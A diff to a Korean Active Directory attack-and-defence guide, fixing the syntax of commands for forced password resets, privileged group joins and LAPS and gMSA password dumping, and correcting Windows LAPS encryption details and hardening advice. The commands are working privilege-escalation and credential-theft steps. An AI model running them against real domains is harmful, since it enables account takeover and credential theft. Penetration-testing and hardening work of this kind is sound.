@@ -184,9 +184,10 @@ User 대상이면 비밀번호 재설정부터 KeyCredentialLink 추가까지 �
 **명령 (예: User 대상 비밀번호 재설정)**:
 
 ```bash
-impacket-changepasswd corp.local/<attacker>:'<pw>'@<dc> \
-  -newpass 'Pwn3dPassw0rd!' -altuser '<victim>' \
-  -reset -k -no-pass  # Kerberos 환경에서는 -k
+# 대상(victim)이 위치 인자, 권한을 가진 계정(attacker)이 -altuser
+# NT 해시를 쓰면 -altpass 대신 -althash
+impacket-changepasswd -reset corp.local/<victim>@<dc> \
+  -newpass 'Pwn3dPassw0rd!' -altuser 'corp.local/<attacker>' -altpass '<pw>'
 
 # 또는 net rpc
 net rpc password '<victim>' 'Pwn3dPassw0rd!' -U '<attacker>%<pw>' -S <dc>
@@ -269,8 +270,8 @@ Help Desk 그룹에 부여되지만 **"Account Operators"** 가 부적절하게 
 자가 추가되면 그 그룹 권한 획득.
 
 ```bash
-impacket-net group <priv-group> -add <attacker> \
-  corp.local/<attacker>:'<pw>' -dc-ip 10.0.0.10
+impacket-net -dc-ip 10.0.0.10 corp.local/<attacker>:'<pw>'@<dc> \
+  group -name '<priv-group>' -join <attacker>
 # impacket-net.py는 최신 버전에 있음. 구버전은 ldapmodify 또는 PowerView.
 
 # PowerView (Windows)
@@ -377,7 +378,7 @@ Remove-DomainGroupMember -Identity 'Domain Admins' -Members '<attacker>'
 | 제품 | 속성 | 등장 | 암호화 |
 |---|---|---|---|
 | **레거시 LAPS** (Microsoft LAPS, 별도 설치) | `ms-Mcs-AdmPwd`, `ms-Mcs-AdmPwdExpirationTime` | 2015+ | 평문 저장 (LDAP ACL로 보호) |
-| **Windows LAPS** (내장, 2023+) | `msLAPS-Password`, `msLAPS-EncryptedPassword`, `msLAPS-PasswordExpirationTime` | 2023 (Windows Server 2019/22, Windows 10/11 업데이트 포함) | **DPAPI-NG 암호화** 가능 (Key Trust) |
+| **Windows LAPS** (내장, 2023+) | `msLAPS-Password`, `msLAPS-EncryptedPassword`, `msLAPS-PasswordExpirationTime` | 2023 (Windows Server 2019/22, Windows 10/11 업데이트 포함) | **DPAPI-NG 암호화** 가능 (지정한 계정·그룹만 복호화) |
 
 **전환 중인 조직은 두 속성이 공존**하므로 공격자는 양쪽 다 조회합니다.
 
@@ -399,20 +400,22 @@ ldapsearch -x -H ldap://10.0.0.10 -D '<attacker>@corp.local' \
 **impacket 기반**:
 
 ```bash
-# 레거시
-impacket-lapsdump -u <user> -p '<pw>' -d corp.local -ts 10.0.0.10
+# impacket (레거시 ms-Mcs-AdmPwd와 신 LAPS 속성 모두 조회)
+impacket-GetLAPSPassword corp.local/<user>:'<pw>' -dc-ip 10.0.0.10
 
-# 신 LAPS (Windows LAPS) — 2023 LAPS 전용 도구 사용
+# 신 LAPS (Windows LAPS)
 # NetExec (nxc)로 두 포맷 모두 지원
 nxc ldap 10.0.0.10 -u <user> -p '<pw>' --laps
 ```
 
 > [!note] 2023 LAPS 암호화(`msLAPS-EncryptedPassword`)
-> Windows LAPS를 **Key Trust 암호화** 로 설정하면 비밀번호가
+> Windows LAPS의 **비밀번호 암호화**를 켜면 비밀번호가
 > `msLAPS-EncryptedPassword`에 저장되고 **DPAPI-NG 로 암호화**되어
-> 원격 조회만으로는 평문을 얻지 못합니다. 복호화에는 설정된 **Key Admins
-> 또는 머신 자체**의 개인키가 필요. 신 LAPS는 **"읽기 ACE를 받아도
-> 평문이 아닐 수 있다"**는 점이 운영상 큰 변화입니다.
+> 읽기 권한만으로는 평문을 얻지 못합니다. 복호화는 정책
+> (`ADPasswordEncryptionPrincipal`)으로 지정한 계정·그룹(기본값: 해당 도메인의
+> Domain Admins)만 가능하며, 도메인 기능 수준 Windows Server 2016 이상이
+> 필요합니다. 신 LAPS는 **"읽기 ACE를 받아도 평문이 아닐 수 있다"**는 점이
+> 운영상 큰 변화입니다.
 
 ### 4.3 비밀번호 획득 후
 
@@ -428,7 +431,7 @@ impacket-wmiexec '<domain>/administrator:<laps-pw>@<target>'
 - LAPS 읽기 ACE 를 **"로컬 관리자 비밀번호 조회가 필요한 운영자 그룹"**
   으로 최소화. 흔한 실수는 **"Domain Users 가 ms-Mcs-AdmPwd 읽기"** 가
   OU 전체로 상속된 경우
-- Windows LAPS는 **Key Trust 암호화** 활성화로 추가 보호
+- Windows LAPS는 **비밀번호 암호화** 활성화로 추가 보호
 - **Just-in-Time**: PAM(Privileged Access Management) 연동으로 **필요
   시점에만** 읽기 허용
 
@@ -457,9 +460,6 @@ NT 해시를 얻습니다.
 ```bash
 # gMSADumper (Python)
 python3 gMSADumper.py -u <user> -p '<pw>' -d corp.local
-
-# impacket getKey (최신 버전)
-impacket-getKey -u <user>@corp.local -p '<pw>' -d corp.local <gmsa-name>$
 
 # NetExec
 nxc ldap 10.0.0.10 -u <user> -p '<pw>' --gmsa
@@ -705,7 +705,6 @@ DCSync 자체는 **데이터를 가져올 뿐 ACL 을 영구 변경하지 않습
 | `changepasswd` 가 "Access denied" | Protected Users 가 대상이거나 `User-Change-Password` 확장권만 있고 ForceChangePassword 없음 | ForceChangePassword 확장권이 포함된 ACE 재확인 |
 | `dacledit`/`owneredit` 가 성공 응답인데 BloodHound 그래프에 반영 안 됨 | BloodHound 수집이 캐시된 상태 | 재수집 (`-c ACL` 만 돌려도 됨) |
 | 공격 후 `gpupdate` 실행했는데 반영 안 됨 | GPC `versionNumber` 와 GPT `gpt.ini` 의 버전이 불일치 | 둘 다 증가시키거나 pyGPOAbuse 재실행 |
-| `DCSync` 가 되지만 `krbtgt` 만 거부 | DC 가 2016+ 에서 **PDC/RODC 정책**으로 krbtgt 복제 제한 | 다른 DC 지정, `-dc-ip` 교체 |
 | ACL 변조 원복 중 "Access denied" | 변조로 **자기 자신이 ACL 접근을 잃음** | 다른 Principal 로 재인증, 사전 "비상 원복 계정" 준비 |
 
 ---
@@ -742,7 +741,7 @@ Workstation(PAW)**.
 
 ### 11.4 LAPS 접근 제한
 
-- 신 LAPS 도입 + `msLAPS-EncryptedPassword` (Key Trust) 활성
+- 신 LAPS 도입 + `msLAPS-EncryptedPassword` (암호화) 활성
 - 레거시 `ms-Mcs-AdmPwd` 가 남아있다면 **삭제 또는 Deny ACE**
 - 읽기 ACE 는 **Help Desk 서브셋** 또는 PAM 시스템 자체 서비스 계정만
 
@@ -751,7 +750,7 @@ Workstation(PAW)**.
 - `Default Domain Policy` / `Default Domain Controllers Policy` 변경에
   **4분 이내 알람**
 - 모든 GPO 변경을 **CMDB/ITSM 티켓**과 교차 확인
-- GPO 생성 권한(Group Policy Creator Owners) 멤버 **최소 2명**
+- GPO 생성 권한(Group Policy Creator Owners) 멤버는 **최소한으로**
 
 ### 11.6 Just-in-Time 관리
 
